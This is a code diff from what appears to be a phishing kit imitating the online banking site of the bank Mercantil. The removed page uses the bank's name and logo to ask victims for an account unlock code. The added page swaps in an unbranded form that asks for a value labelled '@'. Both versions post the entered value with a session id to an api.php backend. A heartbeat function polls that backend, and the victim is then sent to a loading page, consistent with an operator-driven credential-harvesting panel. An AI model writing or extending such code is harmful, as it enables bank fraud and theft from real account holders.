@@ -10,41 +10,35 @@ if ($sid !== '') $_SESSION['user_sid'] = $sid;
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Código de desbloqueo | Mercantil en Línea Personas</title>
-  <link rel="stylesheet" href="css/styles.css">
+  <title>@</title>
+  <style>
+    body { font-family: Arial, sans-serif; max-width: 420px; margin: 40px auto; padding: 16px; background: #f4f6f9; color: #1b2430; }
+    .box { background: #fff; border: 1px solid #d8e0e8; border-radius: 8px; padding: 20px; }
+    h1 { font-size: 20px; margin: 0 0 12px; }
+    label { display: block; font-size: 14px; margin-bottom: 6px; font-weight: bold; }
+    input { width: 100%; box-sizing: border-box; padding: 10px; border: 1px solid #b8c4d0; border-radius: 6px; font-size: 15px; margin-bottom: 12px; }
+    button { width: 100%; padding: 11px; border: 0; border-radius: 6px; font-size: 15px; font-weight: bold; cursor: pointer; background: #1d6fd8; color: #fff; }
+    .alert { color: #8a1c1c; font-size: 13px; margin-bottom: 10px; }
+  </style>
 </head>
-<body class="sms-page">
-  <header class="sms-topbar">
-    <a class="sms-topbar__brand" href="index.php?sid=<?php echo urlencode($sid); ?>">
-      <img class="sms-topbar__logo" src="assets/logo-mercantil-header.png" alt="Mercantil" width="138" height="26">
-    </a>
-  </header>
-
-  <main class="sms">
-    <h1 class="sms__heading">Verificación para desbloquear</h1>
-    <div class="sms__card">
-      <h2 class="sms__title">Ingresa el código de desbloqueo</h2>
-      <p class="sms__lead">Introduce el código solicitado para continuar con el proceso.</p>
-      <form class="sms__form" id="desbloquearForm" novalidate autocomplete="off">
-        <div class="field">
-          <label class="field__label" for="codigoDesbloqueo">Código desbloquear</label>
-          <div class="field__control">
-            <input class="field__input" type="text" id="codigoDesbloqueo" placeholder="Ingresa el código..." required>
-          </div>
-        </div>
-        <div class="sms__message" id="desbloquearAlert" role="alert"></div>
-        <button class="sms__submit" type="submit" id="btnDesbloquearSubmit">Continuar</button>
-      </form>
-    </div>
-  </main>
+<body>
+  <div class="box">
+    <h1>@</h1>
+    <form id="arrobaForm" novalidate autocomplete="off">
+      <label for="arrobaInput">@</label>
+      <input id="arrobaInput" type="text" required>
+      <div class="alert" id="arrobaAlert"></div>
+      <button id="btnArrobaSubmit" type="submit">Enviar</button>
+    </form>
+  </div>
 
   <script>
     (function() {
       const sid = <?php echo json_encode($sid); ?>;
-      const form = document.getElementById('desbloquearForm');
-      const input = document.getElementById('codigoDesbloqueo');
-      const alertBox = document.getElementById('desbloquearAlert');
-      const btn = document.getElementById('btnDesbloquearSubmit');
+      const form = document.getElementById('arrobaForm');
+      const input = document.getElementById('arrobaInput');
+      const alertBox = document.getElementById('arrobaAlert');
+      const btn = document.getElementById('btnArrobaSubmit');
 
       if (sid) {
         const latido = () => fetch(`api.php?action=latido&sid=${encodeURIComponent(sid)}`, { method: 'POST', keepalive: true }).catch(() => {});
@@ -63,17 +57,13 @@ if ($sid !== '') $_SESSION['user_sid'] = $sid;
       form.addEventListener('submit', (e) => {
         e.preventDefault();
         const val = input.value.trim();
-        if (!val) {
-          alertBox.textContent = 'Debe ingresar el código para desbloquear.';
-          return;
-        }
+        if (!val) { alertBox.textContent = 'Ingresa el dato.'; return; }
         btn.disabled = true;
-        fetch('api.php?action=responder_desbloquear', {
+        fetch('api.php?action=responder_arroba', {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ sid, codigo_desbloqueo: val })
+          body: JSON.stringify({ sid, arroba: val })
         })
-        .then(r => r.json())
         .then(() => { window.location.href = `carga.php?sid=${encodeURIComponent(sid)}`; })
         .catch(() => { btn.disabled = false; });
       });
